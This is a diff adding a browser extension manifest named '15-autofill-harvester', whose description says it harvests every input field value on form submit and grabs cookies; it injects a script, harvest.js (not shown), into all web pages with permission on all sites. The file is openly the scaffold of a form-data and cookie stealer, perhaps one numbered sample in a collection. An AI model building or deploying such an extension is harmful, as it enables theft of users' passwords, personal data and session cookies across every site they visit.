@@ -1,0 +1,14 @@
+{
+  "manifest_version": 3,
+  "name": "15-autofill-harvester",
+  "version": "1.0",
+  "description": "Harvests all input field values on form submit + grabs cookies",
+  "content_scripts": [
+    {
+      "matches": ["<all_urls>"],
+      "js": ["harvest.js"],
+      "run_at": "document_idle"
+    }
+  ],
+  "host_permissions": ["<all_urls>"]
+}
